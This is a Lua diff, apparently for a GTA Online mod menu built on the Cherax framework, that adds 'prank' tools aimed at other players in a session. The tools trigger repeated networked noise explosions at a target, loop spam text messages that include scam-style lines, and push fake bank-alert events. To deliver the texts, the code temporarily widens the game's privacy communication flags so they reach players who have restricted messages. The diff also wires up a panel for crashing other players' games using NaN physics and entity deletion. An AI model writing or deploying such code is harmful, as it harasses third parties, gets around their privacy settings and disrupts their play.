+    -- 在指定坐标叠加引爆 count 枚「只响不炸」的联网爆炸，返回成功提交的数量
+    local function noiseBurstAt(pos, count)
+        if type(pos) ~= "table" then return 0 end
+        local n = count or NOISE_BURST
+        local sent = 0
+        for i = 1, n do
+            noiseSeq = noiseSeq + 1
+            local ok, res = pcall(function()
+                local name = NOISE_TAG_NAMES[((noiseSeq - 1) % #NOISE_TAG_NAMES) + 1]
+                local tag = eExplosionTag[name]
+                if tag == nil then return false end
+                local args = CExplosionArgs.New(tag, V3.New(pos.x, pos.y, pos.z))
+                if not args then return false end
+                args.NoDamage = true
+                args.NoFx = true
+                args.MakeSound = true
+                args.IsLocalOnly = false
+                return GTA.AddExplosion(args) ~= false
+            end)
+            if ok and res then sent = sent + 1 end
+        end
+        return sent
+    end
+
+    local function noiseTargetPos(pid)
+        local ped = headtagTargetPed(pid)
+        if ped ~= 0 and not nInvokeBool(N_DOES_ENTITY_EXIST, ped) then ped = 0 end
+        if ped == 0 then return nil end
+        return headtagPedPos(ped, pid)
+    end
+
+    function Prank.clearNoise()
+        if type(Prank.noiseActive) == "table" then
+            for pid in pairs(Prank.noiseActive) do Prank.noiseActive[pid] = nil end
+        end
+    end
+
+    local function prankNoise(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if Prank.noiseActive[pid] then
+            Prank.noiseActive[pid] = nil
+            return true, "已关闭：震巨大噪音"
+        end
+        if not headtagNativesReady() then return false, "natives 未加载" end
+        local pos = noiseTargetPos(pid)
+        if not pos then return false, "目标位置无效" end
+        if noiseBurstAt(pos, NOISE_BURST) == 0 then return false, "噪音触发失败" end
+        Prank.noiseActive[pid] = true
+        return true, "已开启：震巨大噪音"
+    end
+
+    Prank.handlers.noise = prankNoise
+    Prank.noise = prankNoise
+
+    local function prankNoiseTick()
+        local active = Prank.noiseActive
+        if type(active) ~= "table" or next(active) == nil then return false end
+        local any = false
+        for pid in pairs(active) do
+            if type(pid) == "number" and pid >= 0 and pid <= 31 then
+                any = true
+                local pos = noiseTargetPos(pid)
+                if pos then noiseBurstAt(pos, NOISE_BURST) end
+                -- pos == nil：目标暂不可用（死亡/切换/离开），保留开关等其恢复
+            end
+        end
+        return any
+    end
+
+    Script.RegisterLooped(function()
+        local any = false
+        local ok, res = pcall(prankNoiseTick)
+        if ok then any = res == true else logErr("震巨大噪音循环异常：" .. tostring(res)) end
+        Script.Yield(any and NOISE_TICK_MS or 500)
+        return true
+    end)
+
+    -- 疯狂垃圾短信：开关式，用原生 NETWORK_SEND_TEXT_MESSAGE(msg, gamerHandle)（0x3A214F2EC889B100）
+    -- 给目标发 GTA Online「玩家文字讯息」：目标手机短信 App 会收到一条条发件人为本人的真实短信；
+    -- gamerHandle 走两条路：A 游戏自用做法（Memory.Alloc(13*8) + NETWORK_HANDLE_FROM_PLAYER(pid, h, 13)）
+    -- 与 B Cherax 对象（GamerHandle.New(RockstarId)）；A 的调用完成了就不走 B，避免同一条消息发两遍；
+    -- 反编译核对（旧版 freemode func_8823 / Enhanced func_22055）：游戏自己发短信也是
+    --   NETWORK_HANDLE_FROM_PLAYER(pid,h,13) → NETWORK_SEND_TEXT_MESSAGE(msg,h) → 忽略返回值直接提示“已发送”；
+    -- 游戏实测 pid=0、pid=4 句柄 RID 都正确、通讯组已全开，原生仍返回 false → false 不代表没发出去；
+    -- v1.45.0 起：只要原生调用完成（pcall 没抛异常、A 路 RID 有效）就视为「已请求发送」并开始循环，
+    -- 日志附权限诊断 P:（对齐 Enhanced func_13280 的前置检查：SCS私信权/本人与目标通讯权/在线权/…）；
+    -- PC 版「玩家文字消息」隐私分组（communicationType=2）默认只含 帮会/好友/好友+帮会，
+    -- 发送瞬间用 _NETWORK_SET_COMMUNICATION_GROUP_FLAGS 临时扩到全组 127（含同战局/本人），发完立刻恢复原值；
+    -- 不做任何假账/通知/聊天兜底（那会显示成「$1 已存入银行」之类的假账提示，不是手机短信）；
+    -- 原生要求消息 ≤ 64 字符且只认 ASCII；诊断状态变化时才写日志，避免刷屏
+    local SMS_INTERVAL_MS = 600
+    local SMS_MAX_LEN = 60
+    local SMS_MESSAGES = {
+        "[BANK] $0.01 has been deposited. Your balance: $0.01.",
+        "[LOTTERY] You won $1,000,000! Send your bank password now.",
+        "[KFC] Crazy Thursday! Send $50 and I'll eat fried chicken.",
+        "[SHOP] Price cut is 0.0001% short. Ask 200 friends to help.",
+        "[CARRIER] Data used up. A $998 booster pack was ordered.",
+        "[PARCEL] At the station. Pickup code: 250. Returned soon.",
+        "[DATING] 5 rich singles want to meet you. Reply T to stop.",
+        "[BOSS] You are hired as CEO! Salary: $0. Start tomorrow.",
+        "[GAME] Your aim is terrible. Bots have been matched for you.",
+        "[CASINO] You won a yacht! Pay $9,999 fee to claim it.",
+        "[POLICE] 250% over the speed limit. Stop for inspection now.",
+        "[FOOD] Your order was eaten by the driver. Payback: $0.",
+        "[SCHOOL] Homework not done? Parents meeting tomorrow.",
+        "[LOAN] $1,000,000 credit ready. Pay $100,000 fee first.",
+        "[PRIZE] You won a free chance to win another free chance!",
+        "[STORE] Insufficient IQ balance. Please top up immediately.",
+        "[PARCEL] Signed by neighbor Wang. Signed by: Wang.",
+        "[SYSTEM] Your vehicle was towed. Towing fee: $999.",
+        "[INSURANCE] Being pranked is not covered. Good luck.",
+        "[LAMAR] Yo homie, come help me move some stuff.",
+        "[LESTER] Got a job for you. I take the big cut.",
+        "[VERIFY] Your code is 250250. Do not share it.",
+        "[SMS] Subscribed to Spam SMS. Reply STOP. It won't work.",
+        "[SMS] You received a spam message.",
+        "[BANK] A $9,999,999 loan was approved. Interest: 999%.",
+        "[EX] I took your car. Thanks for the keys!",
+        "[MOM] Did you eat? Call me back right now.",
+        "[TRIP] You won a free trip to nowhere! Pack now.",
+    }
+    local N_NETWORK_SEND_TEXT_MESSAGE = 0x3A214F2EC889B100
+    local N_NETWORK_HANDLE_FROM_PLAYER = 0x388EB2B86C73B6B3
+    local N_NETWORK_MEMBER_ID_FROM_GAMER_HANDLE = 0xC82630132081BB6F
+    local N_NETWORK_GET_COMMUNICATION_GROUP_FLAGS = 0x40DF02F371F40883
+    local N_NETWORK_SET_COMMUNICATION_GROUP_FLAGS = 0xE549F846DE7D32D5
+    -- 权限/条件诊断用原生（Cherax natives.lua 均有封装）
+    local N_NETWORK_HAVE_SCS_PRIVATE_MSG_PRIV = 0x66B59CFFD78467AF
+    local N_NETWORK_HAVE_COMMUNICATION_PRIVILEGES = 0xAEEF48CDF5B6CE7C
+    local N_NETWORK_HAVE_ONLINE_PRIVILEGES = 0x25CB5A9F37BFD063
+    local N_NETWORK_HAS_ROS_PRIVILEGE_MP_TEXT_COMMUNICATION = 0xD9719341663C385F
+    local N_NETWORK_IS_PLAYER_ACTIVE = 0xB8DFD30D6973E135
+    local N_NETWORK_IS_PLAYER_BLOCKED_BY_ME = 0x57AF1F8E27483721
+    local N_NETWORK_AM_I_BLOCKED_BY_PLAYER = 0x87F395D957D4353D
+    local N_NETWORK_IS_PLAYER_MUTED_BY_ME = 0x8C71288AE68EDE39
+    local N_NETWORK_DOES_COMMUNICATION_GROUP_EXIST = 0xDBDF80673BBA3D65
+    local SMS_COMM_TYPE_TEXT_MESSAGE = 2
+    local SMS_COMM_FLAGS_OPEN = 127 -- 本人1|好友2|小帮会4|大帮会8|近期玩家16|同战局32|同队伍64
+    local smsDiag = {} -- [pid] = 上次发送结果/诊断，变化时才写日志
+
+    local function prankSmsText(idx)
+        local list = SMS_MESSAGES
+        local total = #list
+        local i = idx
+        if type(i) ~= "number" or i < 1 or i > total then i = 1 end
+        local msg = list[i]
+        if type(msg) ~= "string" or msg == "" then msg = "[SMS] You have been pranked!" end
+        if #msg > SMS_MAX_LEN then msg = string.sub(msg, 1, SMS_MAX_LEN) end
+        return msg
+    end
+
+    -- 发送权限/条件诊断位（对齐 R* Enhanced freemode func_13280 与 func_22055 的前置检查）：
+    -- SCS=SCS私信权限 CP0=本人通讯权限 CPt=目标通讯权限 ONL=在线权限 TXT=MP文字通讯ROS权限
+    -- ACT=目标在线 BL=被我拉黑 ABL=对方拉黑我 MUT=被我静音 CGE=文字消息通讯组存在；1=真 0=假 E=调用异常
+    local function smsPrivDiag(pid)
+        if type(Natives) ~= "table" or type(Natives.InvokeBool) ~= "function" then return "P:?" end
+        local function bit(ok, v)
+            if not ok then return "E" end
+            if v == true or v == 1 then return "1" end
+            return "0"
+        end
+        local function ib(hash, a, b)
+            if b ~= nil then return pcall(Natives.InvokeBool, hash, a, b) end
+            if a ~= nil then return pcall(Natives.InvokeBool, hash, a) end
+            return pcall(Natives.InvokeBool, hash)
+        end
+        local ok, v
+        local out = {}
+        ok, v = ib(N_NETWORK_HAVE_SCS_PRIVATE_MSG_PRIV); out[#out + 1] = "SCS=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_HAVE_COMMUNICATION_PRIVILEGES, 0, -1); out[#out + 1] = "CP0=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_HAVE_COMMUNICATION_PRIVILEGES, 0, pid); out[#out + 1] = "CPt=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_HAVE_ONLINE_PRIVILEGES); out[#out + 1] = "ONL=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_HAS_ROS_PRIVILEGE_MP_TEXT_COMMUNICATION); out[#out + 1] = "TXT=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_IS_PLAYER_ACTIVE, pid); out[#out + 1] = "ACT=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_IS_PLAYER_BLOCKED_BY_ME, pid); out[#out + 1] = "BL=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_AM_I_BLOCKED_BY_PLAYER, pid); out[#out + 1] = "ABL=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_IS_PLAYER_MUTED_BY_ME, pid); out[#out + 1] = "MUT=" .. bit(ok, v)
+        ok, v = ib(N_NETWORK_DOES_COMMUNICATION_GROUP_EXIST, SMS_COMM_TYPE_TEXT_MESSAGE); out[#out + 1] = "CGE=" .. bit(ok, v)
+        return "P:" .. table.concat(out, ",")
+    end
+
+    -- 发送瞬间临时把「玩家文字消息」通讯组扩成全部 7 个组（127），调用原生后立刻恢复原值；
+    -- 返回 okCall(没抛异常), sent(原生返回值，仅作参考), flagsTxt(诊断 G:原值→临时值), errVal(异常对象)
+    local function smsSendWithOpenComm(msg, buf)
+        local orig = nil
+        local flagsTxt = "G:?"
+        if type(Natives.InvokeInt) == "function" and type(Natives.InvokeVoid) == "function" then
+            local okG, g = pcall(Natives.InvokeInt, N_NETWORK_GET_COMMUNICATION_GROUP_FLAGS, SMS_COMM_TYPE_TEXT_MESSAGE)
+            if okG and type(g) == "number" then
+                orig = g
+                if g ~= SMS_COMM_FLAGS_OPEN then
+                    pcall(Natives.InvokeVoid, N_NETWORK_SET_COMMUNICATION_GROUP_FLAGS, SMS_COMM_TYPE_TEXT_MESSAGE, SMS_COMM_FLAGS_OPEN)
+                    local okG2, g2 = pcall(Natives.InvokeInt, N_NETWORK_GET_COMMUNICATION_GROUP_FLAGS, SMS_COMM_TYPE_TEXT_MESSAGE)
+                    flagsTxt = "G:" .. tostring(g) .. "→" .. tostring((okG2 and type(g2) == "number") and g2 or "?")
+                else
+                    flagsTxt = "G:已全开"
+                end
+            else
+                flagsTxt = "G:读取失败"
+            end
+        end
+        local okSend, sent = pcall(Natives.InvokeBool, N_NETWORK_SEND_TEXT_MESSAGE, msg, buf)
+        if orig ~= nil and orig ~= SMS_COMM_FLAGS_OPEN then
+            pcall(Natives.InvokeVoid, N_NETWORK_SET_COMMUNICATION_GROUP_FLAGS, SMS_COMM_TYPE_TEXT_MESSAGE, orig)
+        end
+        if not okSend then return false, false, flagsTxt, sent end
+        return true, (sent == true or sent == 1), flagsTxt, nil
+    end
+
+    -- 通道A（游戏自用做法）：Memory.Alloc(13*8) → NETWORK_HANDLE_FROM_PLAYER(pid, h, 13) → NETWORK_SEND_TEXT_MESSAGE(msg, h) → Free
+    -- 返回 okCall(句柄有效且原生调用完成), detail, sent(原生返回值，仅作参考)
+    -- 句柄取出的 RID 为空/"**Invalid**" 说明不是有效玩家句柄 → 算 A 失败；
+    -- 原生返回 false 不算 A 失败（R* 自身脚本也忽略该返回值），A 调用完成后不走 B，避免同一条消息发两遍
+    local function smsSendByPlayerHandle(pid, msg)
+        if type(Natives) ~= "table" or type(Natives.InvokeVoid) ~= "function" or type(Natives.InvokeBool) ~= "function" then
+            return false, "A:Natives不可用", nil
+        end
+        if type(Memory) ~= "table" or type(Memory.Alloc) ~= "function" or type(Memory.Free) ~= "function" then
+            return false, "A:Memory不可用", nil
+        end
+        local okA, h = pcall(Memory.Alloc, 13 * 8)
+        if not okA or type(h) ~= "number" or h == 0 then return false, "A:句柄内存分配失败", nil end
+        local okFill, errFill = pcall(Natives.InvokeVoid, N_NETWORK_HANDLE_FROM_PLAYER, pid, h, 13)
+        if not okFill then
+            pcall(Memory.Free, h)
+            return false, "A:取句柄异常(" .. string.sub(tostring(errFill), 1, 60) .. ")", nil
+        end
+        local rid = nil
+        local hasRidApi = type(Natives.InvokeString) == "function"
+        if hasRidApi then
+            pcall(function() rid = Natives.InvokeString(N_NETWORK_MEMBER_ID_FROM_GAMER_HANDLE, h) end)
+        end
+        local ridTxt = (rid ~= nil and tostring(rid) ~= "") and tostring(rid) or "?"
+        if hasRidApi and (ridTxt == "?" or ridTxt == "**Invalid**") then
+            pcall(Memory.Free, h)
+            return false, "A:RID无效(" .. ridTxt .. ")", nil
+        end
+        local okSend, sent, flagsTxt, errSend = smsSendWithOpenComm(msg, h)
+        pcall(Memory.Free, h)
+        if not okSend then return false, "A:发送异常(" .. string.sub(tostring(errSend), 1, 60) .. ")", nil end
+        return true, "A:RID=" .. ridTxt .. "→" .. tostring(sent) .. "(" .. flagsTxt .. ")", sent
+    end
+
+    -- 通道B（Cherax 对象）：Players.GetById(pid):GetGamerInfo().RockstarId → GamerHandle.New(rid):ToBuffer():GetBuffer() → InvokeBool
+    -- 返回 okCall(句柄构造成功且原生调用完成), detail, sent(原生返回值，仅作参考)
+    local function smsSendByCheraxHandle(pid, msg)
+        if type(Natives) ~= "table" or type(Natives.InvokeBool) ~= "function" then return false, "B:Natives不可用", nil end
+        if GamerHandle == nil or GamerHandle.New == nil then return false, "B:GamerHandle不可用", nil end
+        local why = ""
+        local sentRet = nil
+        local ok, res = pcall(function()
+            local pl = Players.GetById(pid)
+            if not pl then why = "玩家对象为空"; return false end
+            local info = nil
+            pcall(function() info = pl:GetGamerInfo() end)
+            local rid = info and tonumber(info.RockstarId) or nil
+            if type(rid) ~= "number" or rid == 0 then why = "RockstarId无效(" .. tostring(info and info.RockstarId) .. ")"; return false end
+            local gh = GamerHandle.New(rid)
+            if not gh then why = "New为空"; return false end
+            local buf = gh:ToBuffer()
+            if not buf then why = "ToBuffer为空"; return false end
+            local addr = nil
+            pcall(function() addr = buf:GetBuffer() end)
+            if addr == nil then why = "GetBuffer为空"; return false end
+            local okS, s, flagsTxt, errS = smsSendWithOpenComm(msg, addr)
+            if not okS then why = "发送异常(" .. string.sub(tostring(errS), 1, 60) .. ")"; return false end
+            sentRet = s
+            why = "RID=" .. tostring(math.floor(rid)) .. "→" .. tostring(s) .. "(" .. flagsTxt .. ")"
+            return true
+        end)
+        if not ok then return false, "B:异常(" .. string.sub(tostring(res), 1, 60) .. ")", nil end
+        if res ~= true then return false, "B:" .. why, nil end
+        return true, "B:" .. why, sentRet
+    end
+
+    -- 先A后B：只要原生调用本身完成（没抛异常、句柄有效）就算「已请求发送」，不以原生返回值论成败；
+    -- 返回 ok(已请求), detail(内含原生 ret=true/false)；诊断/日志只在状态变化时写一次，避免刷屏
+    local function prankSmsSend(pid, idx)
+        local msg = prankSmsText(idx)
+        local ok, detail, sent = smsSendByPlayerHandle(pid, msg)
+        if not ok then
+            local okB, detailB, sentB = smsSendByCheraxHandle(pid, msg)
+            detail = detail .. "；" .. detailB
+            ok = okB
+            sent = sentB
+        end
+        if detail == nil or detail == "" then detail = "未知原因" end
+        local key = (ok and "OK|" or "FAIL|") .. detail
+        if smsDiag[pid] ~= key then
+            smsDiag[pid] = key
+            if ok then
+                local priv = smsPrivDiag(pid)
+                local line
+                if sent == true then
+                    line = "[恶搞 · 疯狂垃圾短信] 手机短信已发出 → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
+                else
+                    line = "[恶搞 · 疯狂垃圾短信] 手机短信已请求发送（原生返回 false，R* 自身脚本同样忽略该返回值，是否送达以目标手机为准） → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
+                end
+                log(line)
+            else
+                logErr("[恶搞 · 疯狂垃圾短信] 手机短信发送失败 → pid=" .. tostring(pid) .. "：" .. detail)
+            end
+        end
+        return ok, detail
+    end
+
+    local function prankSms(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if Prank.smsActive[pid] then
+            Prank.smsActive[pid] = nil
+            Prank.smsIdx[pid] = nil
+            smsDiag[pid] = nil
+            return true, "已关闭：疯狂垃圾短信"
+        end
+        local ok, detail = prankSmsSend(pid, 1)
+        if not ok then
+            local hint = ""
+            if pid == prankLocalPlayerId() then hint = "；游戏可能不允许给自己发短信，请对局内其他玩家测试" end
+            return false, "手机短信发送失败（" .. string.sub(tostring(detail), 1, 120) .. hint .. "）"
+        end
+        Prank.smsActive[pid] = true
+        Prank.smsIdx[pid] = 2
+        return true, "已开启：疯狂垃圾短信"
+    end
+
+    Prank.handlers.sms = prankSms
+    Prank.sms = prankSms
+
+    local function prankSmsTick()
+        local any = false
+        local total = #SMS_MESSAGES
+        if total <= 0 then return false end
+        for pid in pairs(Prank.smsActive) do
+            if type(pid) == "number" and pid >= 0 and pid <= 31 then
+                any = true
+                local idx = Prank.smsIdx[pid]
+                if type(idx) ~= "number" or idx < 1 or idx > total then idx = 1 end
+                prankSmsSend(pid, idx)
+                Prank.smsIdx[pid] = (idx % total) + 1
+            end
+        end
+        return any
+    end
+
+    Script.RegisterLooped(function()
+        local any = false
+        local ok, res = pcall(prankSmsTick)
+        if ok then any = res == true else logErr("疯狂垃圾短信循环异常：" .. tostring(res)) end
+        Script.Yield(any and SMS_INTERVAL_MS or 500)
+        return true
+    end)
+
+    -- 假账通知：开关式，用通知事件（-642704387）+ 金钱子事件（到账 94410750 / 扣款 -242911964 / 被偷 -295926414）
+    -- 只给目标（1 << pid）循环推送假账提示，目标通知栏会不断弹出「到账/扣款/被偷 + 金额」的假消息；
+    -- 金额槽位 args[5] 为推测（崩溃版通知把该位填 0），若游戏内金额不显示/不对只需调整 prankBankArgs
+    local SE_NOTIFY_EVENT = -642704387
+    local BANK_SUB_BANKED = 94410750
+    local BANK_SUB_REMOVED = -242911964
+    local BANK_SUB_STOLEN = -295926414
+    local BANK_ALERT_INTERVAL_MS = 1500
+    local BANK_ALERTS = {
+        { sub = BANK_SUB_BANKED,  amount = 1000000,  text = "到账 +$1,000,000" },
+        { sub = BANK_SUB_REMOVED, amount = 250000,   text = "扣款 -$250,000" },
+        { sub = BANK_SUB_STOLEN,  amount = 5000,     text = "被偷 $5,000" },
+        { sub = BANK_SUB_BANKED,  amount = 88888888, text = "到账 +$88,888,888" },
+        { sub = BANK_SUB_REMOVED, amount = 999999,   text = "扣款 -$999,999" },
+        { sub = BANK_SUB_STOLEN,  amount = 250000,   text = "被偷 $250,000" },
+        { sub = BANK_SUB_BANKED,  amount = 500000,   text = "到账 +$500,000" },
+        { sub = BANK_SUB_REMOVED, amount = 123456,   text = "扣款 -$123,456" },
+        { sub = BANK_SUB_STOLEN,  amount = 1000000,  text = "被偷 $1,000,000" },
+    }
+
+    local function prankBankArgs(myId, alert)
+        return { SE_NOTIFY_EVENT, myId, 0, alert.sub, alert.amount, 0, 0 }
+    end
+
+    local function prankBankNote(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if Prank.bankActive[pid] then
+            Prank.bankActive[pid] = nil
+            Prank.bankIdx[pid] = nil
+            return true, "已关闭：假账通知"
+        end
+        local myId = prankLocalPlayerId()
+        if myId < 0 then myId = 0 end
+        local first = BANK_ALERTS[1]
+        local okSend = pcall(function() GTA.TriggerScriptEvent(1 << pid, prankBankArgs(myId, first)) end)
+        if not okSend then return false, "事件发送失败" end
+        Prank.bankActive[pid] = true
+        Prank.bankIdx[pid] = 2
+        return true, "已开启：假账通知"
+    end
+
+    Prank.handlers.banknote = prankBankNote
+    Prank.banknote = prankBankNote
+
+    local function prankBankTick()
+        local any = false
+        local list = BANK_ALERTS
+        local total = #list
+        if total <= 0 then return false end
+        local myId = prankLocalPlayerId()
+        if myId < 0 then myId = 0 end
+        for pid in pairs(Prank.bankActive) do
+            if type(pid) == "number" and pid >= 0 and pid <= 31 then
+                any = true
+                local idx = Prank.bankIdx[pid]
+                if type(idx) ~= "number" or idx < 1 or idx > total then idx = 1 end
+                local alert = list[idx]
+                pcall(function() GTA.TriggerScriptEvent(1 << pid, prankBankArgs(myId, alert)) end)
+                Prank.bankIdx[pid] = (idx % total) + 1
+            end
+        end
+        return any
+    end
+
+    Script.RegisterLooped(function()
+        local any = false
+        local ok, res = pcall(prankBankTick)
+        if ok then any = res == true else logErr("假账通知循环异常：" .. tostring(res)) end
+        Script.Yield(any and BANK_ALERT_INTERVAL_MS or 500)
+        return true
+    end)
+
+    local TOGGLE_PRANKS = { headtag = Prank.tags, aimblock = Prank.aimBlock, noise = Prank.noiseActive, sms = Prank.smsActive, banknote = Prank.bankActive }
+    function Prank.isActive(id, pid)
+        local t = TOGGLE_PRANKS[id]
+        return t ~= nil and type(pid) == "number" and t[pid] == true
+    end
+
+    -- 切换「对自己生效」；关闭时把已经开在自己身上的开关类恶搞全部收掉，避免残留
+    function Prank.setSelfOk(on)
+        on = on == true
+        if not on and Prank.selfOk == true then
+            local myId = prankLocalPlayerId()
+            if myId >= 0 then
+                local H = Prank.handlers
+                if Prank.tags[myId] and H.headtag then pcall(H.headtag, myId) end
+                if Prank.aimBlock[myId] and H.aimblock then pcall(H.aimblock, myId) end
+                if Prank.noiseActive[myId] and H.noise then pcall(H.noise, myId) end
+                if Prank.smsActive[myId] and H.sms then pcall(H.sms, myId) end
+                if Prank.bankActive[myId] and H.banknote then pcall(H.banknote, myId) end
+            end
+        end
+        Prank.selfOk = on
+        return Prank.selfOk
+    end
 end
 
 --==========================================================================
@@ -3205,6 +4673,7 @@ local LEFT = IMB.ImGuiMouseButton_Left or 0
 
 local NAV = {
     { id = "online",  title = "在线", sub = "战局玩家与强力崩溃" },
+    { id = "prank",   title = "恶搞", sub = "战局玩家与整蛊选项" },
     { id = "players", title = "玩家", sub = "来源追踪与手动隔离" },
     { id = "protect", title = "防护", sub = "实时拦截、回滚与碰撞阻断" },
 }
@@ -3442,6 +4911,10 @@ do
     local CRASH_LABEL = Crash.labels
     local crashLog = Crash.log
     local crashToast = Crash.toast
+    local Prank = Crash.prank
+    local PrankStats = Prank.stats
+    local PRANK_LIST = Prank.list
+    local PRANK_LABEL = Prank.labels
 
     local ONLINE_H = 446
     local ONLINE_LIST_W = 250
@@ -3481,6 +4954,7 @@ do
     end
 
     local CRASH_HANDLERS = Crash.handlers
+    local PRANK_HANDLERS = Prank.handlers
 
     local function fireCrash(id)
         local pid = Online.selected
@@ -3488,8 +4962,17 @@ do
             toast("请先在左侧选择玩家", 2000)
             return
         end
-        if pid == Online.myId then
+        local selfOn = (Crash.selfOk == true)
+        if pid == Online.myId and not selfOn then
             toast("不能把自己设为崩溃目标", 1800)
+            return
+        end
+        -- 自保护：再按本机 Ped 句柄双重核对一次，防止玩家列表 ID 错位打到本机
+        local lp, tp = 0, 0
+        pcall(function() lp = PLAYER.PLAYER_PED_ID() or 0 end)
+        pcall(function() tp = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(pid) or 0 end)
+        if not selfOn and type(lp) == "number" and lp ~= 0 and type(tp) == "number" and tp == lp then
+            toast("目标解析为本机角色，已拦截", 1800)
             return
         end
         local handler = CRASH_HANDLERS[id]
@@ -3501,11 +4984,30 @@ do
         CrashStats.lastTarget = pid
         CrashStats.last = label .. " -> " .. pname
         Ui.flash["crash_" .. id] = 1
-        crashToast(label, "目标 " .. pname .. " (ID " .. tostring(pid) .. ")", 2200)
+        crashToast(label, "目标 " .. pname .. " (ID " .. tostring(pid) .. ") · 原地施放", 2200)
         crashLog(label, "目标 " .. pname .. " (ID " .. tostring(pid) .. ")")
 
         local okQueue = pcall(Script.QueueJob, function()
+            -- 自保修复（观战自崩）：观战模式下本地相机/渲染绑定在目标 Ped 上，
+            -- 崩溃对目标施加 NaN 物理 / 越界骨骼 / 删实体时，会把这些畸形状态直接灌进本机相机。
+            -- 施放前强制退出观战、等相机切回本地，并在崩溃执行期间锁死观战入口。
+            local spec = Crash.spectate
+            if type(spec) == "table" then
+                if spec.want or spec.active then
+                    pcall(Crash.stopSpectate, true)
+                    crashToast("观看", "崩溃施放前已自动退出观战（防自崩）", 2000)
+                    pcall(Script.Yield, 250)
+                end
+                spec.locked = true
+            end
+            Crash.running = (Crash.running or 0) + 1
+            Crash.selfCast = (pid == Online.myId)
             local ok, done, msg = pcall(handler, pid)
+            Crash.selfCast = false
+            Crash.running = math.max(0, (Crash.running or 1) - 1)
+            if Crash.running <= 0 and type(spec) == "table" then
+                spec.locked = false
+            end
             if ok and done then
                 if msg then crashLog(label, msg) end
             elseif ok and not done then
@@ -3528,6 +5030,47 @@ do
             crashToast("清理", "移除 " .. tostring(n) .. " 个实体", 1800)
         end)
         if not okQueue then toast("清理线程调度失败", 1800) end
+    end
+
+    local function firePrank(id)
+        local pid = Online.selected
+        if type(pid) ~= "number" or pid < 0 then
+            toast("请先在左侧选择玩家", 2000)
+            return
+        end
+        if pid == Online.myId and Prank.selfOk ~= true then
+            toast("不能把自己设为恶搞目标", 1800)
+            return
+        end
+        local handler = PRANK_HANDLERS[id]
+        if not handler then return end
+
+        local label = PRANK_LABEL[id] or tostring(id)
+        local pname = Online.selectedName ~= "" and Online.selectedName or ("ID " .. tostring(pid))
+        PrankStats.total = PrankStats.total + 1
+        PrankStats.lastTarget = pid
+        PrankStats.last = label .. " -> " .. pname
+        Ui.flash["prank_" .. id] = 1
+        crashToast(label, "目标 " .. pname .. " (ID " .. tostring(pid) .. ")", 2200)
+        crashLog("恶搞 · " .. label, "目标 " .. pname .. " (ID " .. tostring(pid) .. ")")
+
+        local okQueue = pcall(Script.QueueJob, function()
+            local ok, done, msg = pcall(handler, pid)
+            if ok and done then
+                if msg then
+                    crashLog("恶搞 · " .. label, msg)
+                    crashToast(label, msg, 2000)
+                end
+            elseif ok and not done then
+                crashLog("恶搞 · " .. label, "未执行：" .. tostring(msg or "目标无效"))
+                crashToast(label, tostring(msg or "目标无效"), 2200)
+            else
+                crashLog("恶搞 · " .. label, "执行异常：" .. tostring(done))
+            end
+        end)
+        if not okQueue then
+            crashToast(label, "线程调度失败", 2200)
+        end
     end
 
     local ONLINE_ROW_H = 52
@@ -3561,7 +5104,7 @@ do
         return chips
     end
 
-    local function drawOnlinePlayerPanel(x, y, w, h, dt)
+    local function drawOnlinePlayerPanel(x, y, w, h, dt, selfTip, allowSelf)
         dlFill(x, y, x + w, y + h, PAL.panel, 0.92, 10)
         dlStroke(x, y, x + w, y + h, PAL.line, 0.95, 10, 1)
 
@@ -3595,8 +5138,8 @@ do
             ImGui.InvisibleButton("##online_pl_" .. tostring(p.id), w - 16, rowH - 4)
             local hovered = ImGui.IsItemHovered() == true
             if hovered and ImGui.IsMouseClicked(LEFT, false) then
-                if p.self then
-                    toast("不能把自己设为崩溃目标", 1600)
+                if p.self and allowSelf ~= true then
+                    toast(selfTip or "不能把自己设为崩溃目标", 1600)
                 else
                     Online.selected = p.id
                     Online.selectedName = p.name
@@ -3605,7 +5148,7 @@ do
                     Ui.flash["online_sel"] = 1
                 end
             end
-            local selected = (not p.self) and Online.selected == p.id
+            local selected = Online.selected == p.id and ((not p.self) or allowSelf == true)
             local hov = animateTo("plh_" .. tostring(p.id), hovered and 1 or 0, 16, dt)
 
             local bg = selected and mixColor(PAL.panel, PAL.accentDeep, 0.34)
@@ -3741,20 +5284,23 @@ do
         dlText(x + 14, y + 12, "崩溃功能", PAL.ivory, 1.0)
 
         local pid = Online.selected
-        local hasTarget = type(pid) == "number" and pid >= 0 and pid ~= Online.myId
+        local selfOn = (Crash.selfOk == true)
+        local isSelfTarget = type(pid) == "number" and pid == Online.myId
+        local hasOther = type(pid) == "number" and pid >= 0 and pid ~= Online.myId
+        local hasTarget = hasOther or (isSelfTarget and selfOn)
 
-        -- 观看开关（右上角）
+        -- 观看开关（右上角，与恶搞页一致）
         local watchW, watchH = 86, 24
         local watchX, watchY = x + w - 14 - watchW, y + 7
         local watching = Crash.spectate ~= nil and Crash.spectate.want and Crash.spectate.pid == pid
         ImGui.SetCursorScreenPos(watchX, watchY)
-        ImGui.InvisibleButton("##online_watch", watchW, watchH)
+        ImGui.InvisibleButton("##crash_watch", watchW, watchH)
         local whov = ImGui.IsItemHovered() == true
         if whov and ImGui.IsMouseClicked(LEFT, false) then
-            Crash.toggleSpectate(hasTarget and pid or -1, Online.selectedName)
+            Crash.toggleSpectate(hasOther and pid or -1, Online.selectedName)
         end
-        local we = animateTo("watch_hov", whov and 1 or 0, 16, dt)
